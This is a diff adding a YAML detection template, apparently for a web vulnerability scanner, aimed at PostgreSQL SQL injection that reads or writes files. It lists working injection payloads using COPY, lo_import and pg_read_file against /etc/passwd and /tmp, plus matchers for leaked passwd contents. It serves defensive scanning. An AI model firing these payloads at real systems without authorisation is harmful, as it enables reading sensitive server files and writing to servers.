@@ -1,0 +1,41 @@
+id: sqli-postgresql-copy
+
+info:
+  name: 'PostgreSQL Injection — COPY / Large Object File Read'
+  severity: 'critical'
+  description: |
+    PostgreSQL COPY 명령 및 Large Object(lo_import/lo_export)를 이용한
+    파일 읽기·쓰기 SQLi 탐지.
+    /etc/passwd 등 민감 파일 내용이 응답에 반사되면 취약.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "'; COPY (SELECT '') TO '/tmp/sqli_test'--"
+  - "'; CREATE TABLE sqlitest(t TEXT)--"
+  - "'; COPY sqlitest FROM '/etc/passwd'--"
+  - "1; SELECT lo_import('/etc/passwd')--"
+  - "1 AND 1=(SELECT lo_import('/etc/passwd'))--"
+  - "'; SELECT pg_read_file('/etc/passwd',0,1000)--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'root:x:0:0'
+      - '/bin/bash'
+      - 'daemon:'
+      - 'nobody:x:'
+      - 'postgresql'
+
+  - type: regex
+    regex:
+      - 'root:.*:\d+:\d+:'
+      - '\d+ oid'              # lo_import 성공 시 OID 반환
+
+  - type: status
+    status:
+      - 500
